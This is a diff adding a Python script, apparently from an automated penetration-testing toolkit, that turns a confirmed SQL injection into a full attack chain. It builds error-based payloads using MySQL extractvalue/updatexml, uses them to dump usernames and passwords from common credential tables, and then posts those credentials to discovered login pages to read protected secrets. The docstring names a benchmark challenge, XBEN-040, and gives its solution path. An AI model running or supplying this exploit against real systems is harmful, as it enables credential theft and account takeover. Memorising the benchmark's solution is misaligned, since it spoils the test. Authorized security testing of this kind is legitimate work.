@@ -1,0 +1,249 @@
+#!/usr/bin/env python3
+"""Error-based SQLi data extraction + credential reuse (proof-of-impact).
+
+sqli_detect confirms that a parameter is injectable; this turns that into extracted
+evidence. When a parameter is error-based injectable on MySQL/MariaDB (the server
+reflects database errors), it dumps credential-bearing columns through the error
+channel (extractvalue/updatexml XPATH errors), scans everything for a flag/secret,
+and then REUSES any recovered username/password against discovered login endpoints
+— scanning the post-login response for a secret. That credential-reuse chain is
+what many real engagements need (and what XBEN-040 requires: dump admins.password
+via SQLi, then log in to admin.php to read the flag — the flag is not in the DB).
+
+Fully discovery-driven and app-agnostic: injection points are the existing query
+params of discovered URLs; the dumped tables/columns are conventions, not
+app-specific; login endpoints come from the discovered surface. Read-only
+(SELECT-only payloads; login is a normal auth request — never writes), bounded,
+in-scope only, never raises. Emits the shared {findings,trace} shape.
+"""
+from __future__ import annotations
+
+import argparse
+import html
+import json
+import re
+import sys
+import time
+from urllib.parse import urlparse, parse_qsl, urlencode, urlunparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-sqli-extract-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_INSECURE = False
+_MARK = "qZx7"   # marker wrapped in the XPATH error so we can parse the leak
+_SECRET_RE = re.compile(r"(?:flag|ctf|key|secret|token)\{[^}\r\n]{3,120}\}", re.IGNORECASE)
+# the XPATH error MySQL emits for extractvalue/updatexml: "XPATH syntax error: '~<data>'"
+_XPATH_RE = re.compile(r"XPATH syntax error:\s*'~?([^']*)'", re.IGNORECASE)
+_CRED_TABLES = ("admins", "admin", "users", "user", "accounts", "account",
+                "members", "administrators", "tbl_users", "auth_user")
+_USER_COLS = ("username", "user", "login", "name", "email", "user_name")
+_PASS_COLS = ("password", "passwd", "pass", "pwd", "password_hash", "hash")
+_LOGIN_HINT = re.compile(r"(admin|login|signin|sign-in|auth|session|account)",
+                         re.IGNORECASE)
+
+
+def _sess():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if _INSECURE:
+        s.verify = False
+    return s
+
+
+def _with_param(url, param, value):
+    p = urlparse(url)
+    q = dict(parse_qsl(p.query, keep_blank_values=True))
+    q[param] = value
+    return urlunparse(p._replace(query=urlencode(q)))
+
+
+def _get(sess, url, budget):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(2):
+        try:
+            r = sess.get(url, timeout=_TIMEOUT, allow_redirects=False)
+            time.sleep(0.05)
+            return r
+        except Exception:
+            time.sleep(0.3)
+    return None
+
+
+def _xpath_leak(text):
+    m = _XPATH_RE.search(text or "")
+    if m:
+        return html.unescape(m.group(1)).strip("~").strip()
+    return ""
+
+
+def _payloads(subquery):
+    """extractvalue/updatexml error payloads for string and numeric contexts.
+    Only a LEADING 0x7e marker — a trailing one would be captured into the leaked
+    value and corrupt recovered credentials."""
+    inner = f"concat(0x7e,({subquery}))"
+    ev = f"extractvalue(1,{inner})"
+    ux = f"updatexml(1,{inner},1)"
+    return [
+        f"' AND {ev}-- -", f"' OR {ev}-- -", f"' AND {ux}-- -",
+        f"\" AND {ev}-- -", f" AND {ev}-- -", f"') AND {ev}-- -",
+        f"' AND {ev}#", f"-1 OR {ev}",
+    ]
+
+
+def _extract(sess, url, param, subquery, budget):
+    """Run error-based payloads for a subquery; return the leaked string or ''."""
+    for pl in _payloads(subquery):
+        if budget[0] <= 0:
+            return ""
+        r = _get(sess, _with_param(url, param, pl), budget)
+        if r is None:
+            continue
+        leak = _xpath_leak(r.text)
+        if leak:
+            return leak
+    return ""
+
+
+def _is_error_based(sess, url, param, budget):
+    """Confirm the param is error-based injectable: extractvalue of our constant
+    marker shows up inside an XPATH error. Low-FP gate before dumping."""
+    leak = _extract(sess, url, param, f"SELECT 0x{_MARK.encode().hex()}", budget)
+    return _MARK in leak, leak
+
+
+def _login_candidates(target, urls, login_urls_arg):
+    host = target.lower()
+    out = []
+    for src in (login_urls_arg or "").split(",") :
+        src = src.strip()
+        if src.lower().startswith(("http://", "https://")) and (urlparse(src).hostname or "").lower() == host:
+            out.append(src.split("#")[0])
+    for u in urls:
+        if _LOGIN_HINT.search(urlparse(u).path):
+            out.append(u.split("?")[0].split("#")[0])
+    seen, dedup = set(), []
+    for u in out:
+        if u not in seen:
+            seen.add(u)
+            dedup.append(u)
+    return dedup[:8]
+
+
+def _try_login_reuse(sess, login_urls, pairs, budget, findings, seen):
+    """POST recovered credentials to each login candidate; flag + capture on a
+    secret appearing in the authenticated response."""
+    for lu in login_urls:
+        for user, pw in pairs:
+            if budget[0] <= 0 or not pw:
+                continue
+            body = {"username": user or "admin", "user": user or "admin",
+                    "email": user or "admin", "login": user or "admin",
+                    "password": pw, "pass": pw, "passwd": pw, "submit": "Login"}
+            for kw in ("data", "json"):
+                budget[0] -= 1
+                try:
+                    r = sess.post(lu, timeout=_TIMEOUT, allow_redirects=True, **{kw: body})
+                except Exception:
+                    continue
+                m = _SECRET_RE.search(r.text or "")
+                if m and ("reuse", lu) not in seen:
+                    seen.add(("reuse", lu))
+                    findings.append({
+                        "type": "sql_injection", "severity": "critical", "url": lu,
+                        "param": "password", "confirmed": True, "method": "POST",
+                        "request_body": f"login as '{user}' with SQLi-recovered password",
+                        "response": f"authenticated and read a secret: {m.group(0)}",
+                        "evidence": (f"credentials recovered via error-based SQL injection "
+                                     f"('{user}') were reused to authenticate at {lu}; the "
+                                     f"authenticated response contained a secret — full "
+                                     f"exploit chain; extracted: {m.group(0)}"),
+                        "secret": m.group(0),
+                    })
+                    return True
+    return False
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--login-urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+    urls = [u.strip().split("#")[0] for u in args.urls.split(",")
+            if u.strip().lower().startswith(("http://", "https://"))
+            and (urlparse(u.strip()).hostname or "").lower() == host]
+    param_urls = [u for u in urls if urlparse(u).query]
+
+    sess = _sess()
+    budget = [220]
+    findings, trace, seen = [], [], set()
+    pairs = []
+
+    for url in param_urls[:15]:
+        if budget[0] <= 0:
+            break
+        for prm in [k for k, _v in parse_qsl(urlparse(url).query)][:4]:
+            if budget[0] <= 0:
+                break
+            ok, _leak = _is_error_based(sess, url, prm, budget)
+            if not ok:
+                continue
+            trace.append({"url": url, "param": prm, "error_based": True})
+            # dump credential pairs from conventional tables
+            for tbl in _CRED_TABLES:
+                if budget[0] <= 0:
+                    break
+                pw = ""
+                for pc in _PASS_COLS[:3]:
+                    pw = _extract(sess, url, prm, f"SELECT {pc} FROM {tbl} LIMIT 1", budget)
+                    if pw:
+                        break
+                if not pw:
+                    continue
+                user = ""
+                for uc in _USER_COLS[:3]:
+                    user = _extract(sess, url, prm, f"SELECT {uc} FROM {tbl} LIMIT 1", budget)
+                    if user:
+                        break
+                pairs.append((user, pw))
+                if ("dump", url, prm) not in seen:
+                    seen.add(("dump", url, prm))
+                    sec = _SECRET_RE.search(pw) or _SECRET_RE.search(user)
+                    findings.append({
+                        "type": "sql_injection", "severity": "critical", "url": url,
+                        "param": prm, "confirmed": True, "method": "GET",
+                        "request_body": f"GET {url} [{prm}=error-based extractvalue payload]",
+                        "response": f"leaked {tbl} credential via XPATH error channel",
+                        "evidence": (f"error-based SQL injection in '{prm}' leaked a credential "
+                                     f"from table '{tbl}' through the database error channel "
+                                     f"(username='{user}', password recovered) — data "
+                                     f"exfiltration confirmed"
+                                     + (f"; secret: {sec.group(0)}" if sec else "")),
+                        **({"secret": sec.group(0)} if sec else {}),
+                    })
+                break  # one credential source is enough per param
+
+    # credential reuse: log in with recovered creds and read protected content
+    if pairs:
+        login_urls = _login_candidates(host, urls, args.login_urls)
+        _try_login_reuse(sess, login_urls, pairs, budget, findings, seen)
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "pairs_recovered": len(pairs), "budget_used": 220 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
